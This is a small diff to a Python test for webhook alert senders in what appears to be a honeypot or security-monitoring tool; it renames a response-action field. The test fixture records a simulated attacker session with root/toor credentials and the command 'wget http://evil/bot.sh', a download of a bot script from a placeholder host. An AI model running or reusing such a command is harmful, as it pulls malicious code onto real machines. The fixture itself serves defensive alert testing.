@@ -84,7 +84,7 @@ async def test_webhook_platform_senders() -> None:
         "src_ip": "1.2.3.4",
         "cloudsentinel_risk_score": 90,
         "cloudsentinel_mitre_techniques": ["T1105"],
-        "cloudsentinel_soar_action": "iptables_block",
+        "cloudsentinel_containment_action": "iptables_block",
         "username": "root",
         "password": "toor",
         "input": "wget http://evil/bot.sh",
